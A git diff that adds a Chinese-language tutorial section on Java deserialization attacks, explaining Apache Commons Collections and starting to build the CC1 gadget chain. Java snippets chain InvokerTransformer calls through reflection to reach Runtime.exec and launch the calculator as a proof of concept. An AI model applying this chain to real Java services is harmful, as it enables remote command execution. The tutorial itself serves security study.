@@ -449,4 +449,138 @@ public static void main(String[] args) throws Exception {
 
 > ![](img/22.png)
 
-*注：Java9之后为了保证反射安全，引入了模块系统的访问控制，JDK的模块默认不向未命名模块开放，需要添加虚拟机选项 `--add-opens java.base/java.net=ALL-UNNAMED`*
+*注：Java9+为了保证反射安全，引入了模块系统的访问控制，JDK的模块默认不向未命名模块开放，需要添加虚拟机选项 `--add-opens java.base/java.net=ALL-UNNAMED`*
+
+## Apache Commons Collections
+
+Apache Commons Collections 是 Apache Commons 项目的一部分，旨在扩展 Java Collections Framework 的功能。它提供了丰富的集合类和实用工具，帮助开发者更高效地操作集合数据结构。其核心功能包括新的集合类型、高效的集合操作工具以及强大的集合装饰器
+
+### CC1
+
+在了解Java反序列化漏洞的基本原理后，我们来认识一下著名的CC链。CC链是指Apache Commons Collections库中存在的Java反序列化调用链，由于ACC的使用非常广泛，所以受影响的其他组件也非常多
+
+上文我们提到，Java反序列化漏洞的根本，就是从readObject()入手，通过各种同名方法调用，最终执行Runtime.getRuntime().exec()。所以，我们也来Apache Commons Collections中进行分析，看看是否能找出一条从readObject()到最终执行Runtime.getRuntime().exec()的链条
+
+不过我们寻找的方向是反过来的，先看看哪里能够调用exec()。不过很遗憾，没能在ACC中找到直接调用Runtime.getRuntime().exec()的点，因为这是个危险方法，一般组件不可能随便调用。那有没有可以执行任意方法的方法呢？
+
+在org.apache.commons.collections.functors.InvokerTransformer中，有这样一个方法
+
+```java
+public Object transform(Object input) {
+    if (input == null) {
+        return null;
+    }
+    try {
+        Class cls = input.getClass();
+        Method method = cls.getMethod(iMethodName, iParamTypes);
+        return method.invoke(input, iArgs);
+            
+    } catch (NoSuchMethodException ex) {
+        throw new FunctorException("InvokerTransformer: The method '" + iMethodName + "' on '" + input.getClass() + "' does not exist");
+    } catch (IllegalAccessException ex) {
+        throw new FunctorException("InvokerTransformer: The method '" + iMethodName + "' on '" + input.getClass() + "' cannot be accessed");
+    } catch (InvocationTargetException ex) {
+        throw new FunctorException("InvokerTransformer: The method '" + iMethodName + "' on '" + input.getClass() + "' threw an exception", ex);
+    }
+}
+```
+
+接收一个参数input，获取其字节码，然后调用反射获取一个指定参数类型的方法，最后调用。这不正是反射调用的包装方法吗！来看看iMethodName和iParamTypes是否可控
+
+```java
+public InvokerTransformer(String methodName, Class[] paramTypes, Object[] args) {
+    super();
+    iMethodName = methodName;
+    iParamTypes = paramTypes;
+    iArgs = args;
+}
+```
+
+在有参构造器中可以直接传入，因此可以确认这正是我们需要的最后一步，来编写相关的代码。首先确定Runtime.getRuntime().exec()的方法签名
+
+```java
+public Process exec(String command) throws IOException {
+    return exec(command, null, null);
+}
+```
+
+方法名为exec，参数类型为String
+
+```java
+public static void main(String[] args) throws IOException {
+    InvokerTransformer transformer = new InvokerTransformer("exec", new Class[]{String.class}, new Object[]{"calc"});
+    transformer.transform(Runtime.getRuntime());
+}
+```
+
+暂时的目的是打开windows计算器，所以执行calc命令，然后调用transformer的transform方法，传入Runtime的实例。Runtime在Java中是单例类，所以只能调用getRuntime()来获取Runtime的实例
+
+但是这里不能直接这些写，因为Runtime没有实现Serializable，在序列化的时候会报错，Runtime的实例也必须通过反序列化自己来获取。我们先通过反射来尝试获取
+
+```java
+public static void main(String[] args) throws Exception {
+    InvokerTransformer transformer = new InvokerTransformer("exec", new Class[]{String.class}, new Object[]{"calc"});
+    Class clazz = Runtime.class;
+    Method getRuntime = clazz.getDeclaredMethod("getRuntime");
+    Runtime r = (Runtime) getRuntime.invoke(null);
+    transformer.transform(r);
+}
+```
+
+通过反射获取Runtime的字节码，然后获取Runtime的getRuntime方法，调用方法来获取Runtime的实例。这里需要注意的是，Class类实现了Serializable接口，所以可以安全地进行序列化。同样地，这个反射获取也可以改为通过InvokerTransformer获取
+
+```java
+public static void main(String[] args) throws Exception {
+    // 获取getRuntime()
+    InvokerTransformer getRuntimeTransformer = new InvokerTransformer("getDeclaredMethod", new Class[]{String.class, Class[].class}, new Object[]{"getRuntime", null});
+    Method getRuntime = (Method) getRuntimeTransformer.transform(Runtime.class);
+    // 获取Runtime实例
+    InvokerTransformer runtimeTransformer = new InvokerTransformer("invoke", new Class[]{Object.class, Object[].class}, new Object[]{null, null});
+    Runtime runtime = (Runtime) runtimeTransformer.transform(getRuntime);
+    // 调用Runtime.exec()
+    InvokerTransformer execTransformer = new InvokerTransformer("exec", new Class[]{String.class}, new Object[]{"calc"});
+    execTransformer.transform(runtime);
+}
+```
+
+这里稍微有些难以理解，我们仔细分析一下。在反射中，获取Runtime需要两步，第一步，获取getRuntime()方法；第二步，调用getRuntime()方法获取Runtime实例。所以在InvokerTransformer中也是相同的，需要准备两个InvokerTransformer，第一个用来获取getRuntime()方法，第二个用来调用getRuntime()方法
+
+```java
+// 获取getRuntime()
+InvokerTransformer getRuntimeTransformer = new InvokerTransformer("getDeclaredMethod", new Class[]{String.class, Class[].class}, new Object[]{"getRuntime", null});
+Method getRuntime = (Method) getRuntimeTransformer.transform(Runtime.class);
+```
+
+首先调用Class类的getDeclaredMethod()方法，参数为需要获取的方法名getRuntime，所以第一步的InvokerTransformer的构造器的第一个参数methodName为需要调用的方法getDeclaredMethod；第二参数paramTypes为getDeclaredMethod方法的参数类型，查阅源码可以得知
+
+```java
+@CallerSensitive
+public Method getDeclaredMethod(String name, Class<?>... parameterTypes)
+    throws NoSuchMethodException, SecurityException {
+    checkMemberAccess(Member.DECLARED, Reflection.getCallerClass(), true);
+    Method method = searchMethods(privateGetDeclaredMethods(false), name, parameterTypes);
+    if (method == null) {
+        throw new NoSuchMethodException(getName() + "." + name + argumentTypesToString(parameterTypes));
+    }
+    return method;
+}
+```
+
+所以第二参数为new Class[]{String.class, Class[].class}，可变参数实际上就是一个参数数组；第三参数是调用getDeclaredMethod时传入的参数，也就是我们想要获取的方法的名称。在反射调用时我的写法为clazz.getDeclaredMethod("getRuntime")，实际上少写了第二参数null，在构造InvokerTransformer时必须写上，否则会报错IllegalArgumentException
+
+> ![](img/23.png)
+
+InvokerTransformer构造完成后调用transform方法，方法的参数就是Runtime.class，因为getDeclaredMethod方法位于Runtime.class中。所以，再来看第二步就比较简单了
+
+```java
+// 获取Runtime实例
+InvokerTransformer runtimeTransformer = new InvokerTransformer("invoke", new Class[]{Object.class, Object[].class}, new Object[]{null, null});
+Runtime runtime = (Runtime) runtimeTransformer.transform(getRuntime);
+```
+
+现在已经拿到了getRuntime()方法，需要调用方法的invoke()方法，构造InvokerTransformer。第一参数是需要调用的对象的方法名，也就是invoke；第二参数是invoke方法自己的参数签名，用于定位具体的方法，因为Java中支持方法重载，一个类中可以出现同名方法；第三参数是传入invoke方法的参数，在反射时我只写了一个null，构造InvokerTransformer时参数数量必须与签名保持一致，所以必须是两个null
+
+然后调用InvokerTransformer的transform方法，传入getRuntime对象，就可以调用getRuntime()获取Runtime实例了
+
+> ![](img/24.png)
+
